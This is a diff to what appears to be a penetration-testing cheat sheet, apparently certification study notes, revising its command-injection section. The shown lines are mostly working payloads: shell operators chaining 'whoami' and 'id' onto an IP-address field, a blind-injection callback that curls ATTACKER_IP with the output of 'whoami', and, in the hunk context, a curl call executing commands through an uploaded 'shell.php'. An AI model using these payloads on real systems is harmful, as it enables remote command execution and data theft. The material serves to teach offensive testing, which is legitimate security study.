@@ -53,12 +53,11 @@ curl -k "https://TARGET/shell.php?c=whoami"                             # execut
 
 ## Command injection
 
+A field whose value reaches a system command. Chain your own on with an operator; the full operator reference, filter and WAF bypasses (spaces, slashes, case, reversing, encoding) and the obfuscation tools are in the [command injection note](/cpts/#tool-command-injection):
+
 ```bash
-# A field passed to a shell. Chain your command on.
-; id          | id          `id`          $(id)
-%0a id        && id         || id
-# Blind: force a delay or call back to you
-; ping -c 3 ATTACKER_IP      ; curl ATTACKER_IP/`whoami`
+127.0.0.1; whoami      | id      `id`      $(id)      %0a id      && id      || id
+; ping -c 3 ATTACKER_IP          ; curl ATTACKER_IP/`whoami`      # blind: delay or callback
 ```
 
 ## Server-side template injection (SSTI)
